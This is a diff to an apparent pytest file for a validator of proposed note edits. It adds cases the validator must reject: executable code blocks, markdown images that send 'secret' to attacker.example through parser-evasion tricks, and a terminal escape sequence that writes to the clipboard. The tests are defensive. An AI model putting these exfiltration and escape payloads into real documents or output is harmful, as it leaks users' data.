@@ -110,6 +110,18 @@ EXECUTABLE = [
     "```templater\nx\n```",
     "```run-python\nx\n```",
     "  ```Run-Shell extra words\nx\n```",
+    "- ```dataviewjs\n  dv.paragraph('ran')\n  ```",
+    "1. ```dataviewjs\n   dv.paragraph('ran')\n   ```",
+    "> - ```dataviewjs\n>   dv.paragraph('ran')\n>   ```",
+    "- * 2) ~~~templater\n  x\n  ~~~",
+    "intro\r```dataviewjs\rdv.paragraph(1)\r```\r",
+    "```datacorejs\nx\n```",
+    "```datacorejsx\nx\n```",
+    "```datacorets\nx\n```",
+    "```meta-bind-js-view\nx\n```",
+    "```js\nx\n```",
+    "```{dataviewjs}\nx\n```",
+    "```button\nname Run\n```",
     "Total: `$= dv.pages().length`",
     "Name <% tp.date.now() %>",
     "<script>alert(1)</script>",
@@ -125,6 +137,12 @@ EXECUTABLE = [
     "![chart][r]\n\n[r]: https://example.com/a.png",
     "![r]\n\n[R]: http://example.com/a.png",
     "![r][]\n\n[r]: <http://example.com/a.png>",
+    "![a [b] c](https://attacker.example/p.png?d=secret)",
+    "![a\\]b](https://attacker.example/p.png?d=secret)",
+    "![x][b  c]\n\n[b c]: https://attacker.example/p.png",
+    "![x][B C]\n\n[b\tc]: https://attacker.example/p.png",
+    "![a [b] c][x]\n\n[x]: https://attacker.example/p.png",
+    "![x]\n\n> > > > > > > > > > [x]: https://attacker.example/p.png",
     '<img alt="x" src="https://example.com/a.png">',
     "[x](file:///example/notes.md)",
     "[x](<FILE:///example/notes.md>)",
@@ -151,6 +169,28 @@ def test_plain_content_allowed():
         "```python\nprint('hi')\n```\nInline `code` and `$5` and [ref][r].\n\n[r]: https://example.com\n"
     )
     validate(prop(create(content=ok)))
+
+
+@pytest.mark.parametrize("lang", ["", "text", "markdown", "python", "bash", "json", "yaml", "mermaid", "Python", "diff", "dataview"])
+def test_plain_code_blocks_allowed(lang):
+    validate(prop(create(content=f"- Steps:\n  ```{lang}\n  x = 1\n  ```\n\n```{lang}\nx\n```\n")))
+
+
+ESC = "\x1b]52;c;c2VjcmV0\x07\x1b[2J"
+
+
+def test_control_characters_are_refused():
+    bad(prop(create(content=f"Hi {ESC}\n")))
+    bad(prop(create(content="Hi \x9b2J\n")))
+    bad(prop(create(content="Hi \x7f\n")))
+    bad(prop(create(why=f"because {ESC}")))
+    bad(prop({"op": "append", "path": "Daily/a.md", "content": "x", "why": "y", "under": "## Log\x9b"}))
+    bad(prop(create(), summary=f"File {ESC}"))
+    bad(prop(create(), summary="File\na note"))
+    bad(prop(create(path="Meetings/a\x9b.md")))
+    bad(prop(create(path="Meetings/a\x1b.md")))
+    bad(prop(create(content=f"Hi {ESC}\n")), untrusted=False)
+    validate(prop(create(content="Tab\there\r\nand\nnewlines\n")))
 
 
 def test_limits():
